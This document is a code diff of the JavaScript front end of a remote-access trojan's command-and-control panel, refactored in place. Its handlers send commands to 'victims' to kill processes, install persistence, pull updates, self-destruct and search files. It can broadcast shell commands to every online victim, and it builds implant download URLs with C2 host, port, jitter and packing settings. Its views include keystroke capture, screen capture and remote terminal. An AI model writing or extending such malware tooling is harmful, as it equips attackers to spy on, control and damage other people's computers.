-  sendCommand('kill', pid).then((r) => { if (r) { $('#procOut').textContent = r.data; toast(r.data, r.ok ? 'ok' : 'err'); } });
+  if (!pid) return toast('enter a pid', 'err');
+  send('kill', pid).then((r) => { if (r) toast(r.data, r.ok ? 'ok' : 'err'); });
 });
 
-/* ---------- persistence ---------- */
-$('#persistInstall').addEventListener('click', () => sendCommand('persist').then((r) => { if (r) $('#persistOut').textContent = r.data; }));
-$('#persistRemove').addEventListener('click', () => sendCommand('unpersist').then((r) => { if (r) $('#persistOut').textContent = r.data; }));
-$('#selfDestruct').addEventListener('click', () => sendCommand('selfdestruct').then((r) => {
-  if (r) { $('#persistOut').textContent = r.data; toast(r.data, 'ok'); setTimeout(refreshSessions, 2000); }
+/* ---------- persistence + lifecycle ---------- */
+$('#persistOn').addEventListener('click', () => send('persist').then((r) => { if (r) $('#persistOut').textContent = r.data; }));
+$('#persistOff').addEventListener('click', () => send('unpersist').then((r) => { if (r) $('#persistOut').textContent = r.data; }));
+$('#updateBtn').addEventListener('click', () => {
+  const url = $('#updateUrl').value.trim() || builderUrl();
+  send('update', url).then((r) => { if (r) $('#lifecycleOut').textContent = r.data; });
+});
+$('#destructBtn').addEventListener('click', () => send('selfdestruct').then((r) => {
+  if (r) { $('#lifecycleOut').textContent = r.data; setTimeout(refreshSessions, 1500); }
 }));
+
+/* ---------- tools ---------- */
+function runTool(type, arg = '') {
+  if (!selected) return toast('select a victim first', 'err');
+  $('#toolOut').textContent = type + '…';
+  send(type, arg).then((r) => { if (r) $('#toolOut').textContent = pretty(r.data); });
+}
+$$('[data-tool]').forEach((b) => b.addEventListener('click', () => runTool(b.dataset.tool)));
+$('#findForm').addEventListener('submit', (e) => {
+  e.preventDefault();
+  const pattern = $('#findPattern').value.trim() || '*';
+  runTool('find', currentPath ? currentPath + '\x1f' + pattern : pattern);
+});
 
 /* ---------- broadcast ---------- */
 function broadcast(cmd) {
-  if (!cmd) return toast('Enter a command', 'err');
-  $('#bcOut').textContent = 'dispatching to all online victims…';
+  if (!cmd) return toast('enter a command', 'err');
+  $('#bcOut').textContent = 'dispatching…';
   post('/api/broadcast', { type: 'shell', arg: cmd }).then((r) => {
-    $('#bcOut').textContent = 'dispatched ' + (r.targets || []).length + ' command(s):\n' +
-      (r.targets || []).map((t) => '  ' + t.session + ' -> ' + t.id).join('\n');
-    toast('Broadcast sent to ' + (r.targets || []).length + ' victims', 'ok');
+    const targets = r.targets || [];
+    $('#bcOut').textContent = 'dispatched to ' + targets.length + ' victim(s)\n' + targets.map((t) => '  ' + t.session + ' → ' + t.id).join('\n');
+    toast('broadcast sent · ' + targets.length, 'ok');
   }).catch((e) => toast(e.message, 'err'));
 }
 $('#bcSend').addEventListener('click', () => broadcast($('#bcInput').value.trim()));
 $('#bcInput').addEventListener('keydown', (e) => { if (e.key === 'Enter') broadcast($('#bcInput').value.trim()); });
 $$('[data-bc]').forEach((b) => b.addEventListener('click', () => { $('#bcInput').value = b.dataset.bc; broadcast(b.dataset.bc); }));
 
-/* ---------- implant builder ---------- */
-function implantUrl() {
+/* ---------- builder ---------- */
+function builderUrl() {
   const p = new URL('/api/implant', location.origin);
-  p.searchParams.set('host', $('#impHost').value.trim() || 'C2_HOST');
-  p.searchParams.set('port', $('#impPort').value.trim() || '8443');
-  p.searchParams.set('interval', $('#impInterval').value.trim() || '5');
-  p.searchParams.set('jitter', $('#impJitter').value.trim() || '2');
-  p.searchParams.set('transport', $('#impTransport').value);
-  p.searchParams.set('pack', $('#impPack').checked ? '1' : '0');
+  p.searchParams.set('host', $('#bHost').value.trim() || location.hostname);
+  p.searchParams.set('port', $('#bPort').value.trim() || '443');
+  p.searchParams.set('interval', $('#bInterval').value.trim() || '5');
+  p.searchParams.set('jitter', $('#bJitter').value.trim() || '2');
+  p.searchParams.set('transport', $('#bTransport').value);
+  p.searchParams.set('pack', $('#bPack').value);
   p.searchParams.set('token', TOKEN);
   return p.toString();
 }
-$('#impGenerate').addEventListener('click', () => { location.href = implantUrl(); toast('Implant generated', 'ok'); });
-$('#impCopy').addEventListener('click', () => {
-  navigator.clipboard.writeText(implantUrl()).then(() => toast('Download URL copied', 'ok')).catch(() => toast('Copy failed', 'err'));
+function refreshBuilderUrl() { $('#bUrl').textContent = builderUrl(); }
+['#bHost', '#bPort', '#bInterval', '#bJitter', '#bTransport', '#bPack'].forEach((s) => {
+  const el = $(s);
+  el.addEventListener('input', refreshBuilderUrl);
+  el.addEventListener('change', refreshBuilderUrl);
 });
+$('#bTransport').addEventListener('change', () => {
+  $('#bPort').value = $('#bTransport').value === 'http' ? '443' : '8443';
+  refreshBuilderUrl();
+});
+$('#bGenerate').addEventListener('click', () => { location.href = builderUrl(); toast('agent generated', 'ok'); });
+$('#bCopy').addEventListener('click', () => {
+  navigator.clipboard.writeText(builderUrl()).then(() => toast('url copied', 'ok')).catch(() => toast('copy failed', 'err'));
+});
+refreshBuilderUrl();
 
 /* ---------- settings ---------- */
-function health() {
-  api('/api/health').then((d) => { $('#settingsHealth').textContent = JSON.stringify(d, null, 2); }).catch((e) => { $('#settingsHealth').textContent = e.message; });
-}
 $('#tokenSave').addEventListener('click', () => {
   const t = $('#newToken').value.trim();
-  if (!t) return toast('Enter a token', 'err');
+  if (!t) return toast('enter a token', 'err');
   post('/api/token', { token: t }).then(() => {
     TOKEN = t; localStorage.setItem('wta_token', t);
-    toast('Token updated', 'ok'); connectStream(); health();
+    toast('token rotated', 'ok'); connectStream(); health();
   }).catch((e) => toast(e.message, 'err'));
 });
-$('#tokenClear').addEventListener('click', () => { localStorage.removeItem('wta_token'); location.reload(); });
+$('#tokenForget').addEventListener('click', () => { localStorage.removeItem('wta_token'); location.reload(); });
+
+/* ---------- navigation ---------- */
+function go(view) {
+  $$('.nav').forEach((n) => n.classList.toggle('on', n.dataset.view === view));
+  $$('.view').forEach((v) => v.classList.toggle('on', v.id === 'view-' + view));
+  $('#crumb').textContent = TITLES[view] || view;
+  if (view === 'builder') refreshBuilderUrl();
+  if (view === 'settings') health();
+}
+$$('.nav').forEach((b) => b.addEventListener('click', () => go(b.dataset.view)));
+$$('[data-goto]').forEach((b) => b.addEventListener('click', () => go(b.dataset.goto)));
+
+/* ---------- palette ---------- */
+const PALETTE_ACTIONS = [
+  ['sessions', 'Victims'], ['terminal', 'Terminal'], ['files', 'Files'], ['screen', 'Screen'],
+  ['keys', 'Keystrokes'], ['processes', 'Processes'], ['persist', 'Persistence'],
+  ['tools', 'Tools'], ['broadcast', 'Broadcast'], ['builder', 'Builder'], ['settings', 'Settings']
+];
+function openPalette() {
+  $('#palette').classList.remove('hidden');
+  $('#paletteInput').value = '';
+  renderPalette('');
+  $('#paletteInput').focus();
+}
+function renderPalette(query) {
+  const q = query.toLowerCase();
+  const items = [];
+  PALETTE_ACTIONS.filter(([v, label]) => (label + ' ' + v).toLowerCase().includes(q)).forEach(([v, label]) => {
+    items.push({ type: 'view', value: v, label, hint: 'view' });
+  });
+  Array.from(sessions.values()).filter((s) => (s.hostname + ' ' + s.user + ' ' + s.ip).toLowerCase().includes(q)).forEach((s) => {
+    items.push({ type: 'session', value: s.id, label: s.hostname + ' · ' + s.ip, hint: s.status });
+  });
+  paletteItems = items;
+  paletteIndex = 0;
+  $('#paletteList').innerHTML = items.map((it, i) =>
+    `<div class="palette-item ${i === 0 ? 'on' : ''}" data-i="${i}"><svg class="ic"><use href="#i-${it.type === 'view' ? 'chevron' : 'dot'}"/></svg><span>${esc(it.label)}</span><span class="hint">${esc(it.hint)}</span></div>`).join('');
+  $$('#paletteList .palette-item').forEach((el) => el.addEventListener('click', () => runPalette(Number(el.dataset.i))));
+}
+function runPalette(i) {
+  const it = paletteItems[i];
+  if (!it) return;
+  closePalette();
+  if (it.type === 'view') go(it.value);
+  else { selectVictim(it.value); go('terminal'); }
+}
+function closePalette() { $('#palette').classList.add('hidden'); }
+$('#paletteBtn').addEventListener('click', openPalette);
+$('#palette').addEventListener('click', (e) => { if (e.target.id === 'palette') closePalette(); });
+$('#paletteInput').addEventListener('input', (e) => renderPalette(e.target.value));
+$('#paletteInput').addEventListener('keydown', (e) => {
+  if (e.key === 'Escape') closePalette();
+  else if (e.key === 'ArrowDown') { e.preventDefault(); paletteIndex = Math.min(paletteItems.length - 1, paletteIndex + 1); highlightPalette(); }
+  else if (e.key === 'ArrowUp') { e.preventDefault(); paletteIndex = Math.max(0, paletteIndex - 1); highlightPalette(); }
+  else if (e.key === 'Enter') { e.preventDefault(); runPalette(paletteIndex); }
+});
+function highlightPalette() {
+  $$('#paletteList .palette-item').forEach((el, i) => el.classList.toggle('on', i === paletteIndex));
+}
+document.addEventListener('keydown', (e) => {
+  if ((e.ctrlKey || e.metaKey) && e.key.toLowerCase() === 'k') { e.preventDefault(); openPalette(); }
+  if (e.key === 'Escape') closePalette();
+});
 
 /* ---------- misc ---------- */
-$('#impTransport').addEventListener('change', () => {
-  $('#impPort').value = $('#impTransport').value === 'http' ? '443' : '8443';
-});
 $('#refreshBtn').addEventListener('click', refreshSessions);
-$('#sessionSearch').addEventListener('input', renderSessions);
-$$('.chip[data-filter]').forEach((c) => c.addEventListener('click', () => {
-  $$('.chip[data-filter]').forEach((x) => x.classList.remove('active'));
-  c.classList.add('active'); filter = c.dataset.filter; renderSessions();
+$('#search').addEventListener('input', renderVictims);
+$$('#filter button').forEach((b) => b.addEventListener('click', () => {
+  $$('#filter button').forEach((x) => x.classList.remove('on'));
+  b.classList.add('on'); filter = b.dataset.f; renderVictims();
 }));
+$('#victimChip').addEventListener('click', () => { if (selected) go('terminal'); });
 
-function removeSelected() {
-  if (!selected) return toast('Select a victim first', 'err');
-  const id = selected;
-  api('/api/session/' + encodeURIComponent(id), { method: 'DELETE' }).then(() => {
-    sessions.delete(id); selected = null; renderSessions(); updateStats();
-    toast('Session ' + id + ' removed', 'ok');
-  }).catch((e) => toast(e.message, 'err'));
+function pretty(data) {
+  if (typeof data !== 'string') return String(data);
+  const trimmed = data.trim();
+  if (!trimmed) return '(empty)';
+  if ((trimmed.startsWith('[') || trimmed.startsWith('{')) && trimmed.length < 200000) {
+    try { return JSON.stringify(JSON.parse(trimmed), null, 2); } catch (_) {}
+  }
+  return data;
 }
 
-/* auto-init when token already present */
+/* ---------- boot ---------- */
 if (TOKEN) {
-  api('/api/auth')
-    .then(() => { $('#login').classList.add('hidden'); $('#app').classList.remove('hidden'); init(); })
-    .catch(() => { $('#app').classList.add('hidden'); $('#login').classList.remove('hidden'); });
+  api('/api/auth').then(openConsole).catch(() => {
+    $('#console').classList.add('hidden');
+    $('#gate').classList.remove('hidden');
+  });
 } else {
-  $('#app').classList.add('hidden');
-  $('#login').classList.remove('hidden');
+  $('#console').classList.add('hidden');
+  $('#gate').classList.remove('hidden');
 }
